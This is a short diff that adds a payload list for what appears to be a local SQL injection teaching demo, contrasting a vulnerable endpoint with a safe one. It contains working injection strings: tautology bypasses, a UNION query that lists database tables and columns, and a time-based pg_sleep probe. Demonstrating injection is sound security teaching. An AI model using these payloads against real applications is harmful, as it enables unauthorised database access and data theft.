@@ -1,0 +1,7 @@
+# Try on http://localhost:8000/demo/sqli?code=PAYLOAD  (DEMO_MODE=true)
+# Then the same on /demo/sqli-safe - nothing leaks.
+
+x' OR '1'='1
+x' OR 1=1 --
+x' UNION SELECT table_name, column_name FROM information_schema.columns --
+x'; SELECT pg_sleep(5) --
